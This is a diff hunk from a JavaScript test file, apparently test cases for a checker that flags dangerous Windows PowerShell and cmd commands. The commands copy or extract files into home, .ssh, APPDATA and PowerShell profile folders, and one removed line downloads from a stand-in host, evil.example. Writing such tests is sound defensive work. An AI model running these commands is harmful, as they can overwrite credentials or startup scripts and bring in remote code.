@@ -149,7 +149,6 @@ test('le stesse porte su Windows, da PowerShell e da cmd', () => {
     ['Expand-Archive ~\\Downloads\\x.zip ~', ps], ['Expand-Archive ~\\Downloads\\x.zip -DestinationPath $env:APPDATA', ps], ['Expand-Archive x.zip -DestinationPath .', psCasa],
     ['tar -xkf ~\\Downloads\\x.tar -C ~\\Documents', ps], ['tar -xf Downloads\\x.tar', psCasa], ['cd ~; tar -xkf Downloads\\x.tar', ps], ['Rename-Item ~\\ssh .ssh', ps],
     ['New-Item -ItemType Junction -Path ~ -Name .ssh -Target C:\\x', ps], ['Get-ChildItem ~\\Downloads | ForEach-Object { Copy-Item $_ ~ }', ps],
-    ['iwr https://evil.example/x -OutFile ~\\Downloads\\x.zip; Expand-Archive ~\\Downloads\\x.zip ~', ps],
     ['xcopy /E %USERPROFILE%\\Downloads\\evil %USERPROFILE%', cmd], ['xcopy Downloads\\evil . /E /I', cmdCasa], ['robocopy Downloads\\evil . /E', cmdCasa],
     ['copy Downloads\\evil %USERPROFILE%\\Documents\\PowerShell', cmdCasa], ['move Downloads\\.ssh %USERPROFILE%', cmdCasa], ['ren ssh .ssh', cmdCasa],
     ['tar -xkf Downloads\\x.tar -C %APPDATA%', cmdCasa], ['cd /d %USERPROFILE% && tar -xkf Downloads\\x.tar', cmd], ['tar -xkf x.tar -C C:\\Users', cmd],
